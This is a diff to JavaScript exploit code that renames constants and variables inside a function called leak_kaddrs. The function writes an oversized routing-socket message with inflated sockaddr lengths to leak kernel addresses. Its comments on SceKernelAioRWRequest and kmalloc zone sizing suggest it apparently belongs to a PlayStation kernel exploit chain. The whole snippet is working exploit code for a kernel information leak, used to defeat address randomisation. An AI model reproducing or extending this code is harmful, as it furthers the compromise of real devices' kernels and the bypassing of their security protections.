@@ -1,11 +1,11 @@
 //#region Contants
 const RTM_GET = 4;
+const RTM_VERSION = 5;
 const RTA_DST = 1;
 const RTA_GATEWAY = 2;
-const RTM_VERSION = 5;
 const RTA_AUTHOR = 0x40;
-const DST_LEN = 0x58;
-const AUTHOR_LEN = 0xff;
+const STACK_LEN = 0x58;
+const LEAK_LEN = 0xff;
 
 const NUM_REQS = 3; // 0x80 kmalloc zone since SceKernelAioRWRequest.sizeof * 3 = 0x78
 const NUM_WORKER = 2;
@@ -351,17 +351,17 @@ function leak_kaddrs() {
 
   msg.rtm.rtm_msglen += sockaddr_in.sizeof;
 
-  const netmask_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
-  netmask_addr.sin_len = DST_LEN;
-  netmask_addr.sin_family = AF_INET;
+  const gateway_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
+  gateway_addr.sin_len = STACK_LEN;
+  gateway_addr.sin_family = AF_INET;
 
-  msg.rtm.rtm_msglen += DST_LEN;
+  msg.rtm.rtm_msglen += STACK_LEN;
 
   const author_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
-  author_addr.sin_len = AUTHOR_LEN;
+  author_addr.sin_len = LEAK_LEN;
   author_addr.sin_family = AF_INET6;
 
-  msg.rtm.rtm_msglen += AUTHOR_LEN;
+  msg.rtm.rtm_msglen += LEAK_LEN;
 
   if (fn.write.invoke(leak_fd, msg.addr, msg.rtm.rtm_msglen).eq(-1)) {
     throw new SyscallError(`Unable to write to fd ${leak_fd} !!`);
@@ -375,7 +375,7 @@ function leak_kaddrs() {
     throw new SyscallError(`Unable to close fd ${fd} !!`);
   }
 
-  const offset = rt_msghdr.sizeof + sockaddr_in.sizeof + DST_LEN;
+  const offset = rt_msghdr.sizeof + sockaddr_in.sizeof + STACK_LEN;
   const size = msg.rtm.rtm_msglen - offset;
 
   if (msg.rtm.rtm_msglen < offset) {
